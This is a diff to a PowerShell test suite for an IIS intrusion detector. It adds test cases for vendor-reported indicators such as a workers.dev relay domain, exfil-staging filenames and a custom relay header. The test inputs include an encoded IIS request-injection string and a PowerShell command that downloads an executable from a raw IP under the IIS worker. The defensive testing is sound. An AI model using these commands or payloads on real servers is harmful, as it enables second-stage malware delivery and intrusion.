@@ -68,6 +68,9 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (-not (Test-NemesIpv4InCidr 'not-an-ip' '143.244.55.0/24')) 'Invalid IPv4 does not match CIDR'
     Assert-True (@(Find-NemesTextIndicator 'not888317.xyz 888317.xyz.evil' $iocs).Count -eq 0) 'Domain token boundaries'
     Assert-True (@(Find-NemesTextIndicator 'https://888317.xyz/path' $iocs).value -contains '888317.xyz') 'Domain in URL'
+    $relay = 'nemesis-relay.infraestrutura-dab.workers.dev'
+    Assert-True (@(Find-NemesTextIndicator "https://$relay/nc.ps1" $iocs | Where-Object type -eq 'domain').value -contains $relay) 'HarfangLab exact relay domain'
+    Assert-True (@(Find-NemesTextIndicator "$relay.evil.example" $iocs | Where-Object value -eq $relay).Count -eq 0) 'Relay domain does not match a longer hostname'
     Assert-True (@(Find-NemesTextIndicator 'https://filebin.net/unrelated/test.ps1' $iocs).Count -eq 0) 'Do not flag shared hosting provider'
     Assert-True (@(Find-NemesTextIndicator 'http://38.33.137.165:30858/WmdrbOther' $iocs | Where-Object type -eq 'url').Count -eq 0) 'Full URL boundary prevents longer-path match'
     Assert-True (@(Find-NemesTextIndicator '"http://38.33.137.165:30858/Wmdrb"' $iocs | Where-Object type -eq 'url').Count -eq 1) 'Full URL inside quotes'
@@ -76,6 +79,7 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Find-NemesTextIndicator 'C:\ProgramData\winsvc.exe.old' $iocs | Where-Object type -eq 'filepath').Count -eq 0) 'File path boundary'
     $encoded = '/%E2%80%9D,1)%E2%80%A8Shared%20Sub%20New/.../Windows/WinSxS/component/default.aspx'
     Assert-True (@(Test-NemesRequest $encoded) -contains 'IIS-REQUEST-INJECTION') 'Encoded request injection'
+    Assert-True (@(Test-NemesRequest '/x%EF%BC%82,1)%E2%80%A8Shared%20Sub%20New/.../Windows/WinSxS/c/default.aspx') -contains 'IIS-REQUEST-INJECTION') 'Full-width quote and encoded line separator'
     Assert-True (@(Test-NemesRequest ($encoded -replace '%', '%25')) -contains 'IIS-REQUEST-INJECTION') 'Double-encoded request injection'
     Assert-True (@(Test-NemesRequest (ConvertFrom-NemesUrlEncoding $encoded)) -contains 'IIS-REQUEST-INJECTION') 'Decoded Unicode request injection'
     Assert-True (@(Test-NemesRequest '/Windows/WinSxS/component/default.aspx') -contains 'IIS-REQUEST-PIVOT') 'WinSxS target is only a pivot'
@@ -158,6 +162,11 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Test-NemesProcess 'vbc.exe' 'w3wp.exe' '') -contains 'IIS-DOTNET-COMPILER') 'VB compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'csc.exe' 'w3wp.exe' '') -contains 'IIS-DOTNET-COMPILER') 'C# compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'MSBuild.exe' 'w3wp.exe' 'MSBuild.exe') -contains 'IIS-MSBUILD-CHILD') 'IIS worker launching MSBuild'
+    Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe') -contains 'IIS-SECOND-STAGE-WIN-EXE') 'Field Effect IIS PowerShell second-stage download'
+    Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'explorer.exe' 'iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe') -contains 'IIS-SECOND-STAGE-WIN-EXE')) 'Second-stage download rule requires IIS worker parent'
+    Assert-True (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_01.txt') 'HarfangLab numeric exfil-staging filename in TEMP'
+    Assert-True (-not (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_x.txt')) 'Exfil-staging filename requires numeric suffix'
+    Assert-True (-not (Test-NemesExfilStagingFile 'C:\inetpub\wwwroot\nemesis_part_01.txt')) 'Exfil-staging filename requires TEMP directory'
     Assert-True (@(Test-NemesProcess 'cmd.exe' 'w3wp.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO') 'ARTEX echo command under IIS ancestry'
     Assert-True (-not (@(Test-NemesProcess 'cmd.exe' 'explorer.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO')) 'ARTEX echo requires IIS ancestry'
     Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe -c "iwr https://random.trycloudflare.com/stage.txt"') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT') 'IIS PowerShell Cloudflare TXT download'
@@ -283,6 +292,17 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     ) | Set-Content $headerLog -Encoding UTF8
     $headerHits = @(Read-NemesW3CLog $headerLog $since $until $iocs | Where-Object Rule -eq 'IIS-X-ATOUXL-REQUEST')
     Assert-True ($headerHits.Count -eq 1 -and $headerHits[0].Indicator -eq 'X-ATOUXL=distribution-marker') 'Unit 42 X-ATOUXL custom header'
+    @(
+        '#Fields: date time cs-method cs-uri-stem cs-uri-query c-ip cs(X-Nemesis-Token)'
+        '2026-12-09 03:00:01 POST /relay - 192.0.2.1 token'
+        '2026-12-09 03:00:02 GET /relay - 192.0.2.1 token'
+        '2026-12-09 03:00:03 POST /relay - 192.0.2.1 -'
+        '#Fields: date time cs-method cs-uri-stem cs-uri-query c-ip cs-x-nemesis-token'
+        '2026-12-09 03:00:04 post /relay - 192.0.2.1 token'
+    ) | Set-Content $headerLog -Encoding UTF8
+    $relayHeaderHits = @(Read-NemesW3CLog $headerLog $since $until $iocs | Where-Object Rule -eq 'HTTP-X-NEMESIS-TOKEN-POST')
+    Assert-True ($relayHeaderHits.Count -eq 2 -and $relayHeaderHits[0].Line -eq 2 -and $relayHeaderHits[1].Line -eq 6) 'HarfangLab token requires POST and a retained nonempty header in either mapped field'
+    Assert-True ($relayHeaderHits[0].SourceId -eq 'harfanglab' -and $relayHeaderHits[0].Indicator -eq 'POST with X-Nemesis-Token header') 'HarfangLab token finding identifies the header without copying its value into the indicator'
     @(
         '#Fields: date time cs-uri-stem cs-uri-query c-ip cs(X-C) cs(X-NT) cs(X-NemesIIS) cs(X-BEEWOS) cs(X-XPRKPD) cs(X-JBWHIR) sc(X-Marker)'
         '2026-12-09 03:01:00 /site/page.aspx - 192.0.2.1 a b deadbeef d e f PWNED-test'
@@ -503,6 +523,17 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     $startupCache = Join-Path $aspTemp 'preStartInitList.web'
     'Synthetic startup registration' | Set-Content $startupCache
     Assert-True (@(Get-NemesFileRule (Get-Item $startupCache) $false $since $iocs).Rule -contains 'FILE-ASPNET-STARTUP-REGISTRATION') 'Unit 42 startup registration in ASP.NET cache'
+    $exfilTemp = Join-Path $temporary 'Temp'
+    $null = New-Item -ItemType Directory -Path $exfilTemp -Force
+    $exfilFile = Join-Path $exfilTemp 'nemesis_part_01.txt'
+    'Synthetic partial' | Set-Content $exfilFile
+    Assert-True (@(Get-NemesFileRule (Get-Item $exfilFile) $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 1) 'HarfangLab numeric exfil filename is TEMP-scoped'
+    # The test directory itself can be under Windows' Temp, so use a synthetic path
+    # rooted outside that tree without writing anywhere outside the test directory.
+    $outsidePath = [System.IO.Path]::Combine([System.IO.Path]::GetPathRoot($temporary), 'nemesiis-test-outside-temp', 'nemesis_part_01.txt')
+    $exfilOutside = [System.IO.FileInfo]::new($outsidePath)
+    Assert-True ($exfilOutside.FullName -notmatch '(?i)[\\/]Temp[\\/]') 'Synthetic outside path does not contain a TEMP directory'
+    Assert-True (@(Get-NemesFileRule $exfilOutside $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 0) 'Exfil filename outside TEMP is not flagged'
     $sorry = Join-Path $temporary 'database.sorry'
     'x' | Set-Content $sorry
     $sorryRule = @(Get-NemesFileRule (Get-Item $sorry) $false $since $iocs | Where-Object Indicator -eq '.sorry')
